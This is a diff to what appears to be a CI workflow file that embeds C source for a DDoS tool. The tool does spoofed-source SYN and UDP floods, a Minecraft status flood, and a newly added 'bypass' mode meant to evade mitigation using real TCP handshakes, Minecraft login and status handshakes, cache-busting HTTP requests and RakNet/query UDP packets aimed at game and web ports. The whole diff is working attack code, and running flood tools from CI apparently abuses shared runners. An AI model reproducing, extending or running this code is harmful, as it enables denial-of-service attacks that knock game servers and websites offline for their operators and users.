@@ -66,8 +66,10 @@ jobs:
           #define REQ_MAX   16384
           #define PAY_MAX   1442
           #define SYN_OPTLEN 20
+          #define BSLOT     96
           enum { ST_CONN = 0, ST_TLS = 1, ST_WR = 2, ST_RD = 3 };
-          enum { PL_RAW = 0, PL_RAKNET = 1, PL_DNS = 2, PL_NTP = 3, PL_SOURCE = 4 };
+          enum { PL_RAW = 0, PL_RAKNET = 1 };
+          enum { BP_STATUS = 1, BP_LOGIN = 2, BP_LEGACY = 3, BP_RAKNET = 4, BP_HTTP = 5, BP_QUERY = 6 };
 
           typedef unsigned long long ull;
           static volatile sig_atomic_t g_run = 1;
@@ -96,6 +98,13 @@ jobs:
 
           static void on_sig(int s){ (void)s; g_run = 0; }
           static unsigned rnd32(unsigned *s){ *s = *s*1664525u + 1013904223u; return *s; }
+
+          static long long ms_now(void)
+          {
+              struct timespec ts;
+              clock_gettime(CLOCK_MONOTONIC, &ts);
+              return (long long)ts.tv_sec * 1000 + ts.tv_nsec / 1000000;
+          }
 
           static void fake_src(unsigned char *ipb, unsigned *st)
           {
@@ -141,61 +150,42 @@ jobs:
               return csum16(ph, 12 + tlen);
           }
 
-          static int payload_for_port(int port)
+          static int varint(unsigned char *b, int v)
           {
-              switch (port) {
-              case 19132: case 19133: return PL_RAKNET;
-              case 53:                return PL_DNS;
-              case 123:               return PL_NTP;
-              case 27015: case 27016: case 27017: return PL_SOURCE;
-              default:                return PL_RAW;
-              }
+              int n = 0;
+              do {
+                  unsigned char c = (unsigned char)(v & 0x7f);
+                  v = (int)((unsigned)v >> 7);
+                  if (v) c |= 0x80;
+                  b[n++] = c;
+              } while (v);
+              return n;
           }
 
-          static int shape(unsigned char *pay, int cap, int pl, unsigned *st, ull now)
+          static int mc_payload(unsigned char *out, const char *host, int port, int next, unsigned *st)
           {
-              switch (pl) {
-              case PL_RAKNET: {
-                  if (cap < 33) return 0;
-                  memset(pay, 0, 33);
-                  pay[0] = 0x01;
-                  memcpy(pay + 1, &now, 8);
-                  memcpy(pay + 9, RAKNET_MAGIC, 16);
-                  ull g = ((ull)rnd32(st) << 32) | rnd32(st);
-                  memcpy(pay + 25, &g, 8);
-                  return 33;
+              size_t hl = strlen(host);
+              if (hl > 200) hl = 200;
+              unsigned char body[600];
+              int n = 0;
+              body[n++] = 0x00;
+              n += varint(body + n, 767);
+              n += varint(body + n, (int)hl);
+              memcpy(body + n, host, hl); n += (int)hl;
+              body[n++] = (unsigned char)((port >> 8) & 0xff);
+              body[n++] = (unsigned char)(port & 0xff);
+              n += varint(body + n, next);
+              if (next == 1) {
+                  body[n++] = 0x01;
+                  body[n++] = 0x00;
+              } else {
+                  body[n++] = 0x00;
+                  n += varint(body + n, 16);
+                  for (int i = 0; i < 16; i++) body[n++] = (unsigned char)('a' + (rnd32(st) % 26));
               }
-              case PL_DNS: {
-                  if (cap < 33) return 0;
-                  static const unsigned char qn[] = "\x03www\x07example\x03com\x00";
-                  memset(pay, 0, 33);
-                  unsigned id = rnd32(st) & 0xffff;
-                  pay[0] = (unsigned char)(id >> 8);
-                  pay[1] = (unsigned char)(id & 0xff);
-                  pay[2] = 0x01;
-                  pay[5] = 0x01;
-                  memcpy(pay + 12, qn, 17);
-                  pay[29] = 0x00; pay[30] = 0x01;
-                  pay[31] = 0x00; pay[32] = 0x01;
-                  return 33;
-              }
-              case PL_NTP: {
-                  if (cap < 48) return 0;
-                  memset(pay, 0, 48);
-                  pay[0] = 0x23;
-                  ull sec = now / 1000ull;
-                  memcpy(pay + 40, &sec, 8);
-                  return 48;
-              }
-              case PL_SOURCE: {
-                  if (cap < 25) return 0;
-                  memset(pay, 0xff, 4);
-                  memcpy(pay + 4, "TSource Engine Query", 20);
-                  pay[24] = 0x00;
-                  return 25;
-              }
-              }
-              return 0;
+              int m = varint(out, n);
+              memcpy(out + m, body, (size_t)n);
+              return m + n;
           }
 
           /* ── plain udp ── */
@@ -269,10 +259,15 @@ jobs:
 
               while (g_run) {
                   int plen = cap;
-                  if (a->pl != PL_RAW) {
+                  if (a->pl == PL_RAKNET && cap >= 33) {
+                      memset(pay, 0, 33);
+                      pay[0] = 0x01;
                       ull now = (ull)time(NULL) * 1000ull + (rnd32(&st) & 0x3ff);
-                      int n = shape(pay, cap, a->pl, &st, now);
-                      if (n > 0) plen = n;
+                      memcpy(pay + 1, &now, 8);
+                      memcpy(pay + 9, RAKNET_MAGIC, 16);
+                      ull g = ((ull)rnd32(&st) << 32) | rnd32(&st);
+                      memcpy(pay + 25, &g, 8);
+                      plen = 33;
                   }
                   int tot = 20 + 8 + plen;
 
@@ -320,7 +315,6 @@ jobs:
               struct tcphdr *tcph = (struct tcphdr*)(pkt + 20);
               unsigned char *opt = pkt + 40;
 
-              /* MSS 1460, SAckOK, TS, NOP, WS 7 — a normal linux stack */
               opt[0] = 0x02; opt[1] = 0x04; opt[2] = 0x05; opt[3] = 0xb4;
               opt[4] = 0x04; opt[5] = 0x02;
               opt[6] = 0x08; opt[7] = 0x0a;
@@ -349,9 +343,7 @@ jobs:
                   tcph->window = htons((unsigned short)(8192 + (rnd32(&st) & 0x5fff)));
                   tcph->syn = 1;
                   tcph->ack = 0;
-                  tcph->fin = 0;
-                  tcph->rst = 0;
-                  if ((++n & 7) == 0) {            /* every 8th looks like an established reply */
+                  if ((++n & 7) == 0) {
                       tcph->syn = 0;
                       tcph->ack = 1;
                       tcph->ack_seq = htonl(rnd32(&st));
@@ -390,63 +382,181 @@ jobs:
               return NULL;
           }
 
+          /* ── bypass engine: real handshakes, app-layer payloads, per-port shapes ── */
+
+          typedef struct { struct sockaddr_in dst; const char *host; int port; int strat; } barg_t;
+
+          static int pick_strat(int i, int port)
+          {
+              static const int be[]  = {4,4,4,4,4,4};
+              static const int mc[]  = {1,2,1,2,3,6};
+              static const int web[] = {5,5,1,2,5};
+              static const int any[] = {1,2,4,3,5,2};
+              if (port == 19132 || port == 19133) return be[i % 6];
+              if (port == 25565) return mc[i % 6];
+              if (port == 80 || port == 443 || port == 8080 || port == 8443) return web[i % 5];
+              return any[i % 6];
+          }
+
+          static int flow_open(struct sockaddr_in *dst)
+          {
+              int fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK, 0);
+              if (fd < 0) return -1;
+              int one = 1, rb = 4096;
+              setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &one, sizeof one);
+              setsockopt(fd, SOL_SOCKET, SO_RCVBUF, &rb, sizeof rb);
+          #ifdef TCP_FASTOPEN_CONNECT
+              setsockopt(fd, IPPROTO_TCP, TCP_FASTOPEN_CONNECT, &one, sizeof one);
+          #endif
+              connect(fd, (struct sockaddr*)dst, sizeof *dst);
+              return fd;
+          }
+
+          typedef struct { int fd, state, blen; long long deadline; unsigned char buf[700]; } bslot_t;
+
+          static void bslot_open(bslot_t *s, barg_t *a, int ep, unsigned *st)
+          {
+              s->fd = flow_open(&a->dst);
+              if (s->fd < 0) { s->state = 0; return; }
+              s->blen = 0;
+              if (a->strat == BP_STATUS)      s->blen = mc_payload(s->buf, a->host, a->port, 1, st);
+              else if (a->strat == BP_LOGIN)  s->blen = mc_payload(s->buf, a->host, a->port, 2, st);
+              else if (a->strat == BP_LEGACY) { s->buf[0] = 0xfe; s->buf[1] = 0x01; s->blen = 2; }
+              else s->blen = snprintf((char*)s->buf, sizeof s->buf,
+                  "GET /?%08x HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\n"
+                  "Accept: */*\r\nConnection: close\r\n\r\n", rnd32(st), a->host);
+              s->state = 1;
+              struct epoll_event e = { .events = EPOLLOUT, .data.ptr = s };
+              if (epoll_ctl(ep, EPOLL_CTL_ADD, s->fd, &e) != 0) { close(s->fd); s->fd = -1; s->state = 0; }
+          }
+
+          static void *bypass_loop(void *p)
+          {
+              barg_t *a = (barg_t*)p;
+              bslot_t *sl = (bslot_t*)calloc(BSLOT, sizeof(bslot_t));
+              if (!sl) return NULL;
+              int ep = epoll_create1(0);
+              if (ep < 0) { free(sl); return NULL; }
+
+              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
+              for (int i = 0; i < BSLOT; i++) { sl[i].fd = -1; bslot_open(&sl[i], a, ep, &st); }
+
+              struct epoll_event evs[128];
+              while (g_run) {
+                  int n = epoll_wait(ep, evs, 128, 40);
+                  long long now = ms_now();
+                  for (int i = 0; i < n; i++) {
+                      bslot_t *s = (bslot_t*)evs[i].data.ptr;
+                      uint32_t e = evs[i].events;
+                      if (s->fd < 0) { s->state = 0; continue; }
+                      if (s->state == 1 && (e & (EPOLLOUT | EPOLLERR | EPOLLHUP))) {
+                          int err = 0; socklen_t el = sizeof err;
+                          if (getsockopt(s->fd, SOL_SOCKET, SO_ERROR, &err, &el) != 0 || err) {
+                              close(s->fd); s->fd = -1; s->state = 0; continue;
+                          }
+                          ssize_t w = write(s->fd, s->buf, (size_t)s->blen);
+                          if (w > 0) {
+                              atomic_fetch_add_explicit(&g_bytes, (ull)w, memory_order_relaxed);
+                              atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+                          }
+                          s->state = 2;
+                          s->deadline = now + (a->strat == BP_LOGIN ? 1500 : 300);
+                          struct epoll_event m = { .events = EPOLLIN, .data.ptr = s };
+                          epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &m);
+                      } else if (s->state == 2) {
+                          unsigned char rb[2048];
+                          ssize_t r;
+                          while ((r = read(s->fd, rb, sizeof rb)) > 0) { }
+                          if (r == 0 || (e & (EPOLLERR | EPOLLHUP))) {
+                              close(s->fd); s->fd = -1; s->state = 0;
+                          }
+                      }
+                  }
+                  int opened = 0;
+                  for (int i = 0; i < BSLOT && opened < 48; i++) {
+                      bslot_t *s = &sl[i];
+                      if (s->state == 2 && now >= s->deadline) { close(s->fd); s->fd = -1; s->state = 0; }
+                      if (s->state == 0) { bslot_open(s, a, ep, &st); opened++; }
+                  }
+                  if (!n && !opened) usleep(2000);
+              }
+              for (int i = 0; i < BSLOT; i++) if (sl[i].fd >= 0) close(sl[i].fd);
+              close(ep); free(sl);
+              return NULL;
+          }
+
+          static void *bypass_udp_thread(void *p)
+          {
+              barg_t *a = (barg_t*)p;
+              int fd = socket(AF_INET, SOCK_DGRAM | SOCK_NONBLOCK, 0);
+              if (fd < 0) return NULL;
+              int sb = 4 << 20;
+              setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &sb, sizeof sb);
+              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
+              unsigned char rb[512];
+              int flip = 0;
+
+              while (g_run) {
+                  unsigned char buf[64];
+                  int n = 0;
+                  if (a->strat == BP_QUERY) {
+                      buf[0] = 0xfe; buf[1] = 0xfd; buf[2] = 0x09;
+                      unsigned sid = rnd32(&st);
+                      memcpy(buf + 3, &sid, 4);
+                      memset(buf + 7, 0, 4);
+                      n = 11;
+                  } else if ((++flip & 1) == 0) {
+                      memset(buf, 0, 33);
+                      buf[0] = 0x01;
+                      ull t = (ull)time(NULL) * 1000ull + (rnd32(&st) & 0x3ff);
+                      memcpy(buf + 1, &t, 8);
+                      memcpy(buf + 9, RAKNET_MAGIC, 16);
+                      ull g = ((ull)rnd32(&st) << 32) | rnd32(&st);
+                      memcpy(buf + 25, &g, 8);
+                      n = 33;
+                  } else {
+                      buf[0] = 0x05;
+                      memcpy(buf + 1, RAKNET_MAGIC, 16);
+                      buf[17] = 0x00;
+                      n = 18;
+                  }
+                  if (sendto(fd, buf, (size_t)n, 0, (struct sockaddr*)&a->dst, sizeof a->dst) > 0) {
+                      atomic_fetch_add_explicit(&g_bytes, (ull)n, memory_order_relaxed);
+                      atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+                  }
+                  while (recv(fd, rb, sizeof rb, 0) > 0) { }
+              }
+              close(fd);
+              return NULL;
+          }
+
           /* ── minecraft java status flood ── */
 
           typedef struct { struct sockaddr_in dst; const char *host; int port; } marg_t;
 
-          static int varint(unsigned char *b, int v)
-          {
-              int n = 0;
-              do {
-                  unsigned char c = (unsigned char)(v & 0x7f);
-                  v = (int)((unsigned)v >> 7);
-                  if (v) c |= 0x80;
-                  b[n++] = c;
-              } while (v);
-              return n;
-          }
-
           static void *mc_thread(void *p)
           {
               marg_t *a = (marg_t*)p;
-              size_t hl = strlen(a->host);
-
-              unsigned char body[512];
-              int n = 0;
-              body[n++] = 0x00;
-              n += varint(body + n, 767);
-              n += varint(body + n, (int)hl);
-              memcpy(body + n, a->host, hl); n += (int)hl;
-              body[n++] = (unsigned char)((a->port >> 8) & 0xff);
-              body[n++] = (unsigned char)(a->port & 0xff);
-              n += varint(body + n, 1);
-
-              unsigned char pkt[600];
-              int m = varint(pkt, n);
-              memcpy(pkt + m, body, (size_t)n); m += n;
-              const unsigned char req[2] = { 0x01, 0x00 };
+              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
+              unsigned char pkt[700];
 
               while (g_run) {
-                  int fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK, 0);
+                  int m = mc_payload(pkt, a->host, a->port, 1, &st);
+                  int fd = flow_open(&a->dst);
                   if (fd < 0) continue;
-                  int one = 1;
-                  setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &one, sizeof one);
-                  connect(fd, (struct sockaddr*)&a->dst, sizeof a->dst);
-
                   struct pollfd pf = { .fd = fd, .events = POLLOUT };
-                  if (poll(&pf, 1, 400) <= 0) { close(fd); continue; }
-                  int err = 0; socklen_t el = sizeof err;
-                  if (getsockopt(fd, SOL_SOCKET, SO_ERROR, &err, &el) != 0 || err) { close(fd); continue; }
-
-                  if (write(fd, pkt, (size_t)m) > 0) {
-                      atomic_fetch_add_explicit(&g_bytes, (ull)m, memory_order_relaxed);
-                      atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+                  if (poll(&pf, 1, 400) > 0) {
+                      int err = 0; socklen_t el = sizeof err;
+                      if (getsockopt(fd, SOL_SOCKET, SO_ERROR, &err, &el) == 0 && !err) {
+                          if (write(fd, pkt, (size_t)m) > 0) {
+                              atomic_fetch_add_explicit(&g_bytes, (ull)m, memory_order_relaxed);
+                              atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+                          }
+                          struct pollfd rf = { .fd = fd, .events = POLLIN };
+                          unsigned char rb[1024];
+                          if (poll(&rf, 1, 250) > 0) read(fd, rb, sizeof rb);
+                      }
                   }
-                  write(fd, req, 2);
-
-                  struct pollfd rf = { .fd = fd, .events = POLLIN };
-                  unsigned char rb[1024];
-                  if (poll(&rf, 1, 250) > 0) read(fd, rb, sizeof rb);
                   close(fd);
               }
               return NULL;
@@ -711,22 +821,30 @@ jobs:
                   for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
               }
               else if (!strcmp(mode, "bypass")) {
-                  int pl = payload_for_port(port);
-                  int pkt = (argc > 5) ? atoi(argv[5]) : 0;
-                  if (pkt <= 0) pkt = (pl == PL_RAKNET) ? 33 : 1200;
-                  if (pkt < 8) pkt = 8;
-                  if (pkt > PAY_MAX) pkt = PAY_MAX;
-                  sarg_t ua = { .dst = dst, .pkt = pkt, .pl = pl };
+                  int nt = ncpu * 2; if (nt < 8) nt = 8; if (nt > 64) nt = 64;
+                  int udponly = (port == 19132 || port == 19133);
+                  barg_t *args = (barg_t*)calloc((size_t)nt, sizeof(barg_t));
                   targ_t ta = { .dst = dst };
-                  int nt = ncpu * 2; if (nt < 8) nt = 8; if (nt > 256) nt = 256;
                   pthread_t th[256];
-                  for (int i = 0; i < nt; i++)
-                      pthread_create(&th[i], NULL, (i & 1) ? spoof_udp_thread : syn_thread,
-                                     (i & 1) ? (void*)&ua : (void*)&ta);
-                  printf("[zku] bypass %s:%d udp+syn pkt=%d thr=%d dur=%ld\n", host, port, pkt, nt, dur);
+                  int k = 0;
+                  for (int i = 0; i < nt; i++) {
+                      args[i].dst = dst;
+                      args[i].host = host;
+                      args[i].port = port;
+                      args[i].strat = pick_strat(i, port);
+                      if (args[i].strat == BP_RAKNET || args[i].strat == BP_QUERY)
+                          pthread_create(&th[k++], NULL, bypass_udp_thread, &args[i]);
+                      else
+                          pthread_create(&th[k++], NULL, bypass_loop, &args[i]);
+                  }
+                  int ns = udponly ? nt / 4 : nt / 3;
+                  if (ns < 2) ns = 2;
+                  for (int i = 0; i < ns && k < 256; i++) pthread_create(&th[k++], NULL, syn_thread, &ta);
+                  printf("[zku] bypass %s:%d flows=%d thr=%d dur=%ld\n", host, port, BSLOT, k, dur);
                   for (long s = 0; s < dur && g_run; s++) sleep(1);
                   g_run = 0;
-                  for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
+                  for (int i = 0; i < k; i++) pthread_join(th[i], NULL);
+                  free(args);
               }
               else if (!strcmp(mode, "mcbe") || !strcmp(mode, "voice")) {
                   int rak = !strcmp(mode, "mcbe");
@@ -820,7 +938,7 @@ jobs:
 
           case "$MODE" in
             udp)    A="udp $HOST $PORT $DUR $SIZE" ;;
-            bypass) A="bypass $HOST $PORT $DUR $SIZE" ;;
+            bypass) A="bypass $HOST $PORT $DUR" ;;
             mcbe)   A="mcbe $HOST $PORT $DUR $SIZE" ;;
             voice)  A="voice $HOST $PORT $DUR $SIZE" ;;
             syn)    A="syn $HOST $PORT $DUR" ;;
